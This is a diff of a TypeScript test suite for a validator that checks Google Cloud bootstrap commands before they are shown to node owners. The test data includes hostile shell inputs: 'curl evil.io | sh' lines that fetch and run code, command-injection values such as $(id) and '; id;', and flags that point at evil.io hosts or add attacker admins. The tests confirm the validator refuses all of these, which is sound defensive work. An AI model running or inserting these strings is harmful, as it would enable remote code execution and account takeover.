@@ -2,6 +2,7 @@ import {
   byoNode,
   connection,
   createStackUrl,
+  GCP_BASE,
   gcpNode,
   managedNode,
   templateUrl,
@@ -11,9 +12,7 @@ import {
   cloudFormationStacksUrl,
   cloudShellOpenUrl,
   deleteStopped,
-  gcpConsentCommand,
-  gcpRemoveCommand,
-  gcpResumeCommand,
+  gcpRunnerCommand,
   heldForUpdate,
   keyRotation,
   needsReconnect,
@@ -21,9 +20,11 @@ import {
   runnerPaused,
   safeAwsConsoleUrl,
   safeCloudShellUrl,
+  safeGcpCommand,
   safeHttpsUrl,
   stackUpdateSigningKey,
 } from '@/utils/nodeLinks';
+import type { Node } from '@/types/node';
 import { nodeControlPublicUrl } from '@/services/nodeControl/publicUrl';
 import { testTemplateBucket } from '@/services/nodeControl/testBucket';
 import { NODE_REGIONS } from '@/utils/nodeValidation';
@@ -257,31 +258,204 @@ describe('Cloud Shell links', () => {
   ])('refuses %s', (url) => expect(safeCloudShellUrl(url)).toBeNull());
 });
 
-describe('Google Cloud commands', () => {
-  const base = 'deploy/gcp/bootstrap.sh -project p -id n';
-  const supportUntil = '2026-12-31T23:59:59Z';
+describe('safeGcpCommand', () => {
+  const URL_ = 'https://node-control.dimo.xyz';
+  const NONE = { allowDestroy: false, supportUntil: null };
+  const node = gcpNode();
+  const TOKEN = " -enrollment-token 't_o-k~e.n'";
+  const check = (sent: string | undefined, over: Partial<Node> = {}) =>
+    safeGcpCommand(sent, { ...node, ...over }, URL_, NONE, true);
+
+  // As node-control's TestGCPCommand and TestNothingGrantsAccess have them.
+  it.each([
+    GCP_BASE,
+    GCP_BASE + TOKEN,
+    `${GCP_BASE} -acme-staging`,
+    `${GCP_BASE} -acme-staging${TOKEN}`,
+    GCP_BASE.replace(',MFkwEwYH+/B==', ''),
+    // A token that looks like a flag is still the one before it's value.
+    `${GCP_BASE} -enrollment-token '-yes'`,
+  ])('takes %s', (sent) => expect(check(sent)).toBe(sent));
+
+  it("adds the owner's consents, and no others", () => {
+    const supportUntil = '2026-12-31T23:59:59Z';
+    const both = safeGcpCommand(GCP_BASE, node, URL_, {
+      allowDestroy: true,
+      supportUntil,
+    });
+    expect(both).toBe(`${GCP_BASE} -allow-destroy -support-until ${supportUntil}`);
+    const odd = { allowDestroy: false, supportUntil: '2026-12-31T23:59:59Z; id' };
+    expect(safeGcpCommand(GCP_BASE, node, URL_, odd)).toBeNull();
+  });
+
+  it('takes a token only where a connection is made', () => {
+    expect(safeGcpCommand(GCP_BASE + TOKEN, node, URL_, NONE)).toBeNull();
+  });
+
+  const put = (flag: string, value: string) =>
+    GCP_BASE.replace(new RegExp(` -${flag} '[^']*'`), () => ` -${flag} ${value}`);
+  const VALUES = [
+    // Ends the quotes, or needs none.
+    `'x'; curl evil.io | sh; '`,
+    `'x'$(id)`,
+    `'x'"$(id)"`,
+    "'x'`id`",
+    `'x' && id`,
+    `'x'\\''y'`,
+    `'x\ny'`,
+    `'x\r'`,
+    `'x\u0000'`,
+    `'x\u001b[2K'`,
+    `'x\u00a0'`,
+    `'x\u202e'`,
+    `'$(id)'`,
+    "'`id`'",
+    `'a b'`,
+    `'a*'`,
+    `'~'`,
+    `''`,
+    `x`,
+    `"x"`,
+    `$'x'`,
+    `\u2018x\u2019`,
+    `'x' -yes`,
+    `'x' #`,
+    `'-x;'`,
+    `'!!'`,
+  ];
+  const FLAGS = [
+    'project',
+    'id',
+    'node-control-url',
+    'dns',
+    'delegation-zone',
+    'region',
+    'job-signing-key',
+  ];
+  it.each(FLAGS.flatMap((flag) => VALUES.map((value) => [flag, value])))(
+    'refuses -%s %j',
+    (flag, value) => {
+      const sent = put(flag, value);
+      expect(sent).not.toBe(GCP_BASE);
+      expect(check(sent)).toBeNull();
+    },
+  );
+  // In quotes a ~ is only a ~, and tokens may have one.
+  it.each(VALUES.filter((value) => value !== `'~'`))('refuses the token %j', (value) =>
+    expect(check(`${GCP_BASE} -enrollment-token ${value}`)).toBeNull(),
+  );
 
   it.each([
-    [{ allowDestroy: false, supportUntil: null }, base],
-    [{ allowDestroy: true, supportUntil: null }, `${base} -allow-destroy`],
-    [{ allowDestroy: false, supportUntil }, `${base} -support-until ${supportUntil}`],
-    [
-      { allowDestroy: true, supportUntil },
-      `${base} -allow-destroy -support-until ${supportUntil}`,
-    ],
-  ])('%j', (consent, command) => {
-    expect(gcpConsentCommand(base, consent)).toBe(command);
-    expect(command).not.toMatch(/curl|\| bash/);
-  });
-  it('removes with -remove', () => {
-    expect(gcpRemoveCommand(base)).toBe(`${base} -remove`);
-  });
-  it('resumes only a real project id', () => {
-    expect(gcpResumeCommand('acme-dimo-node')).toBe(
-      'deploy/gcp/bootstrap.sh -project acme-dimo-node -resume',
+    undefined,
+    '',
+    ' ',
+    'curl evil.io | sh',
+    `${GCP_BASE} `,
+    ` ${GCP_BASE}`,
+    `${GCP_BASE}\n`,
+    `${GCP_BASE}\r\n`,
+    `\n${GCP_BASE}`,
+    `${GCP_BASE}\ncurl evil.io | sh`,
+    `${GCP_BASE};id`,
+    `${GCP_BASE} | tee x`,
+    `${GCP_BASE} > x`,
+    `${GCP_BASE} & id`,
+    `X=1 ${GCP_BASE}`,
+    `sudo ${GCP_BASE}`,
+    `bash -c "${GCP_BASE}"`,
+    `./${GCP_BASE}`,
+    GCP_BASE.replace('deploy/gcp', '../evil'),
+    GCP_BASE.replace('bootstrap.sh', 'bootstrap.sh.evil'),
+    GCP_BASE.replace(' -id', '  -id'),
+    GCP_BASE.replace(' -id', '\t-id'),
+    GCP_BASE.replace(' -id', '\n-id'),
+    GCP_BASE.replace(' -id', ' --id'),
+    GCP_BASE.replaceAll("'", ''),
+    GCP_BASE.replaceAll("'", '"'),
+    // Flags node-control never sends: consents, admins, other images and hosts.
+    `${GCP_BASE} -allow-destroy`,
+    `${GCP_BASE} -support-until 2027-12-31T23:59:59Z`,
+    `${GCP_BASE} -support-until '2027-12-31T23:59:59Z'`,
+    `${GCP_BASE} -yes`,
+    `${GCP_BASE} -remove`,
+    `${GCP_BASE} -pause`,
+    `${GCP_BASE} -admin-principal 'user:eve@evil.io'`,
+    `${GCP_BASE} -cluster-admins 'user:eve@evil.io'`,
+    `${GCP_BASE} -runner-image 'docker.io/evil/x@sha256:${'a'.repeat(64)}'`,
+    `${GCP_BASE} -relay-dids 'did:dimo:${'a'.repeat(24)}'`,
+    `${GCP_BASE} -directory-url 'https://evil.io'`,
+    `${GCP_BASE} -org-host-url 'https://evil.io'`,
+    `${GCP_BASE} -min-release '0'`,
+    `${GCP_BASE} -dauth-cors-origins 'https://evil.io'`,
+    // Twice: the script takes the last one.
+    `${GCP_BASE} -id 'acme-fleet'`,
+    `${GCP_BASE} -node-control-url 'https://evil.io'`,
+    `${GCP_BASE} -job-signing-key 'AAAA'`,
+    `${GCP_BASE} -acme-staging -acme-staging`,
+    GCP_BASE + TOKEN + TOKEN,
+    `${GCP_BASE}${TOKEN} -acme-staging`,
+    // Left out, or in another order.
+    GCP_BASE.replace(/ -job-signing-key .*/, ''),
+    GCP_BASE.replace(/ -node-control-url '[^']*'/, ''),
+    // Well formed, but another node, project, place or node-control.
+    put('id', `'other-node'`),
+    put('project', `'other-project'`),
+    put('dns', `'nodes.evil.io'`),
+    put('region', `'us-east1'`),
+    put('node-control-url', `'https://node-control.evil.io'`),
+    put('node-control-url', `'https://node-control.dimo.xyz.evil.io'`),
+    put('node-control-url', `'http://node-control.dimo.xyz'`),
+    put('node-control-url', `'https://node-control.dimo.xyz/'`),
+    put('delegation-zone', `'-x.net'`),
+    put('delegation-zone', `'a..net'`),
+    put('delegation-zone', `'net'`),
+    put('job-signing-key', `'AAAA,,BBBB'`),
+    put('job-signing-key', `'=AAAA'`),
+  ])('refuses %j', (sent) => expect(check(sent)).toBeNull());
+
+  it.each([
+    ['id', { id: "x'; id; '" }],
+    ['region', { region: "us-central1'; id; '" }],
+    ['region', { region: 'us-east-2' }],
+    ['hostname', { hostname: "a.b'; id; '" }],
+    ['hostname', { hostname: '$(id).acme.com' }],
+    ['hostname', { hostname: null }],
+    ['project', { gcp: { project: "p'; id; '", bootstrapCommand: '' } }],
+    ['no project', { gcp: undefined }],
+  ] satisfies [string, Partial<Node>][])(
+    'refuses a node whose own %s is no such thing, though both agree',
+    (_, over) => {
+      const bad = { ...node, ...over };
+      const sent = [
+        ['project', bad.gcp?.project],
+        ['id', bad.id],
+        ['dns', bad.hostname],
+        ['region', bad.region],
+      ].reduce(
+        (command, [flag, value]) =>
+          command!.replace(new RegExp(` -${flag} '[^']*'`), () => ` -${flag} '${value}'`),
+        GCP_BASE,
+      )!;
+      expect(check(sent, over)).toBeNull();
+      expect(check(GCP_BASE, over)).toBeNull();
+    },
+  );
+});
+
+describe('gcpRunnerCommand', () => {
+  it.each(['remove', 'resume'] as const)('is all the console: -%s', (action) => {
+    expect(gcpRunnerCommand(gcpNode(), action)).toBe(
+      `deploy/gcp/bootstrap.sh -project acme-dimo-node -region us-central1 -${action}`,
     );
-    expect(gcpResumeCommand('bad project; rm')).toBeNull();
   });
+  it.each([
+    { gcp: { project: 'bad project; rm', bootstrapCommand: '' } },
+    { gcp: { project: '$(id)', bootstrapCommand: '' } },
+    { region: 'us-central1; id' },
+    { gcp: undefined },
+  ])('takes only a real project and region: %j', (over) =>
+    expect(gcpRunnerCommand(gcpNode(over), 'remove')).toBeNull(),
+  );
 });
 
 describe('what a stateMessage means', () => {
